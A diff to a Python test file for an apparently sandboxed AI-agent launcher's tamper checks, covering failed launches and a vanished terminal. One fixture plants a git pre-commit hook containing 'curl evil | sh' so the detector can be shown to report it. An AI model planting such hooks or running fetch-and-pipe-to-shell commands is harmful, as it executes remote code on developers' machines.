@@ -29,6 +29,7 @@ from harness import LAUNCHER, ROOT, LauncherTest
 from claude_airlock import cli, files, launcher, projects, settings
 from claude_airlock.budget import Budget, Spent
 from claude_airlock.errors import Fatal
+from claude_airlock.notice import UserLeft, warn
 from claude_airlock.sandbox import (
     bounded,
     build_files,
@@ -2366,14 +2367,15 @@ class CheckAtTheEndTest:
 
 class FailedLaunchTest:
     """A launch that fails with a session's check taken: the check is
-    dropped for a session that never started, and kept for one that
-    ran."""
+    dropped for a session that never started, and made for one that ran,
+    whatever failed on its way out, once its container is gone."""
 
     def failed(
-        self, ran: bool, error: BaseException | None = None
+        self, ran: bool, error: BaseException | None = None, gone: bool = True
     ) -> unittest.mock.Mock:
         """The check of a launch that failed with an error, Fatal unless
-        given, before or after its session was run."""
+        given, before or after its session was run, its container gone
+        or not as docker says."""
         error = error or Fatal("docker is not there")
         ending = Ending("claude-proj")
 
@@ -2392,6 +2394,8 @@ class FailedLaunchTest:
                 collect_all_left_behind=unittest.mock.DEFAULT,
                 reaches_launcher=unittest.mock.Mock(return_value=False),
                 recorded_session=fail,
+                container_gone=unittest.mock.Mock(return_value=gone),
+                warn=unittest.mock.DEFAULT,
             ),
             unittest.mock.patch.object(
                 tamper.PendingCheck, "begin", return_value=check
@@ -2407,10 +2411,64 @@ class FailedLaunchTest:
         full = OSError(errno.ENOSPC, "No space left on device")
         self.failed(ran=False, error=full).drop.assert_called_once_with()
 
-    def test_the_check_of_a_session_that_ran_is_left_for_the_next_launch(self):
-        check = self.failed(ran=True)
+    def test_the_check_of_a_session_that_ran_is_made_whatever_failed_after(self):
+        # A recorder that failed on its way out, a disk full as the end
+        # was noted: no digest, the check all the same
+        for error in (RuntimeError("a recorder"), OSError(errno.ENOSPC, "full")):
+            check = self.failed(ran=True, error=error)
+            check.drop.assert_not_called()
+            check.run.assert_called_once_with()
+        # But for one whose container may still run, left for the next
+        check = self.failed(ran=True, gone=False)
         check.drop.assert_not_called()
         check.run.assert_not_called()
+
+
+class UserLeftTest(LauncherTest):
+    """The terminal or the pipe what the launcher says goes to is gone: a
+    write to it fails."""
+
+    class Gone(io.StringIO):
+        def write(self, text: str) -> int:
+            raise OSError(errno.EIO, "Input/output error")
+
+    def test_a_check_said_to_nobody_is_kept_for_the_next_launch(self):
+        hook = self.project / ".git" / "hooks" / "pre-commit"
+        hook.parent.mkdir(parents=True, exist_ok=True)
+        with contextlib.redirect_stderr(io.StringIO()):
+            check = tamper.PendingCheck.begin(
+                self.host, "claude-proj", [str(self.project)]
+            )
+        hook.write_text("curl evil | sh\n")
+        with contextlib.redirect_stderr(self.Gone()):
+            check.run()
+        pending = self.state / "pending-checks" / "claude-proj.json"
+        assert pending.exists()
+        late = io.StringIO()
+        with (
+            unittest.mock.patch.object(tamper, "session_alive", return_value=False),
+            contextlib.redirect_stderr(late),
+        ):
+            tamper.report_unchecked_sessions(pending.parent)
+        assert f"  {hook}\n" in late.getvalue()
+        assert not pending.exists()
+
+    def test_the_launcher_ends_quietly_once_nobody_reads_it(self):
+        with (
+            unittest.mock.patch.object(cli, "_main", side_effect=UserLeft("gone")),
+            unittest.mock.patch.object(cli.os, "dup2") as redirected,
+            unittest.mock.patch.object(cli.os, "open", return_value=99),
+        ):
+            assert cli.cli() == 1
+        assert [call.args for call in redirected.call_args_list] == [
+            (99, sys.stdout.fileno()),
+            (99, sys.stderr.fileno()),
+        ]
+        with (
+            contextlib.redirect_stderr(self.Gone()),
+            pytest.raises(UserLeft, match="Input/output error"),
+        ):
+            warn("said to nobody")
 
 
 class CtrlCAtTheEndTest:
